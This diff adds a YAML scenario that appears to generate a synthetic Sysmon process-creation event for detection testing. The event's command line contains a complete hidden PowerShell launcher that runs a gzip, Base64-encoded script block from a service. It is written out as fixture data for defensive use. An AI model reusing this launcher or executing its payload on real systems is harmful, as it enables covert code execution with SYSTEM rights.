@@ -1,0 +1,108 @@
+type: scenario
+description: |
+  A service runs a command shell whose command line requests a hidden
+  PowerShell with a compressed, Base64-encoded script. Sysmon EID 1
+  (Process Create) records C:\Windows\System32\cmd.exe started by
+  services.exe as NT AUTHORITY\SYSTEM at System integrity in session 0,
+  with a /b /c command line that asks
+  start to run powershell.exe minimized with -nop -w hidden -noni and an
+  inline -c script. That script picks either powershell.exe or the
+  powershell.exe under %windir%\syswow64, depending on [IntPtr]::Size, and
+  builds a ProcessStartInfo to start it with a hidden window and a further
+  -c script that decompresses a gzip, Base64-encoded block and runs it as a
+  script block. The event records the shell launch and its command line,
+  not how the service was created or what the decoded script does.
+tags: [eid1]
+mitre:
+  tactics: [execution]
+  techniques: [T1059.001, T1569.002]
+
+state:
+  domain_short:        CORP
+  domain_tld:          local
+  domain_short_lower:  fn.lower(ref.domain_short)
+  domain_fqdn:         "${ref.domain_short_lower}.${ref.domain_tld}"
+  computer:            gen.hostname(class=windows-workstation, domain=ref.domain_fqdn)
+  sysmon_pid:          gen.int(min=1000, max=3999)
+  sysmon_tid:          gen.int(min=1000, max=9999)
+  event_record_id:     gen.int(min=5000, max=99999)
+  logon_guid_raw:      fn.upper(gen.uuid())
+  logon_guid:          "{${ref.logon_guid_raw}}"
+  process_guid_raw:    fn.upper(gen.uuid())
+  process_guid:        "{${ref.process_guid_raw}}"
+  process_id:          gen.int(min=4000, max=9999)
+  parent_guid_raw:     fn.upper(gen.uuid())
+  parent_process_guid: "{${ref.parent_guid_raw}}"
+  parent_process_id:   gen.int(min=400, max=900)
+
+steps:
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Sysmon
+            "@Guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+          EventID: 1
+          Version: 5
+          Level: 4
+          Task: 1
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.event_record_id
+          Correlation: {}
+          Execution:
+            "@ProcessID": ref.sysmon_pid
+            "@ThreadID": ref.sysmon_tid
+          Channel: Microsoft-Windows-Sysmon/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": RuleName
+              "#text": "-"
+            - "@Name": UtcTime
+              "#text": gen.timestamp(format=sysmon)
+            - "@Name": ProcessGuid
+              "#text": ref.process_guid
+            - "@Name": ProcessId
+              "#text": ref.process_id
+            - "@Name": Image
+              "#text": "C:\\Windows\\System32\\cmd.exe"
+            - "@Name": FileVersion
+              "#text": "10.0.14393.0 (rs1_release.160715-1616)"
+            - "@Name": Description
+              "#text": Windows Command Processor
+            - "@Name": Product
+              "#text": "Microsoft® Windows® Operating System"
+            - "@Name": Company
+              "#text": Microsoft Corporation
+            - "@Name": OriginalFileName
+              "#text": Cmd.Exe
+            - "@Name": CommandLine
+              "#text": 'C:\Windows\system32\cmd.exe /b /c start /b /min powershell.exe -nop -w hidden -noni -c "if([IntPtr]::Size -eq 4){$b=''powershell.exe''}else{$b=$env:windir+''\syswow64\WindowsPowerShell\v1.0\powershell.exe''};$s=New-Object System.Diagnostics.ProcessStartInfo;$s.FileName=$b;$s.Arguments=''-noni -nop -w hidden -c &([scriptblock]::create((New-Object System.IO.StreamReader(New-Object System.IO.Compression.GzipStream((New-Object System.IO.MemoryStream(,[System.Convert]::FromBase64String(''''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''''))),[System.IO.Compression.CompressionMode]::Decompress))).ReadToEnd()))'';$s.UseShellExecute=$false;$s.RedirectStandardOutput=$true;$s.WindowStyle=''Hidden'';$s.CreateNoWindow=$true;$p=[System.Diagnostics.Process]::Start($s);"'
+            - "@Name": CurrentDirectory
+              "#text": "C:\\Windows\\system32\\"
+            - "@Name": User
+              "#text": "NT AUTHORITY\\SYSTEM"
+            - "@Name": LogonGuid
+              "#text": ref.logon_guid
+            - "@Name": LogonId
+              "#text": "0x3e7"
+            - "@Name": TerminalSessionId
+              "#text": 0
+            - "@Name": IntegrityLevel
+              "#text": System
+            - "@Name": Hashes
+              "#text": "MD5=F4F684066175B77E0C3A000549D2922C,SHA256=935C1861DF1F4018D698E8B65ABFA02D7E9037D8F68CA3C2065B6CA165D44AD2,IMPHASH=3062ED732D4B25D1C64F084DAC97D37A"
+            - "@Name": ParentProcessGuid
+              "#text": ref.parent_process_guid
+            - "@Name": ParentProcessId
+              "#text": ref.parent_process_id
+            - "@Name": ParentImage
+              "#text": "C:\\Windows\\System32\\services.exe"
+            - "@Name": ParentCommandLine
+              "#text": "C:\\Windows\\system32\\services.exe"
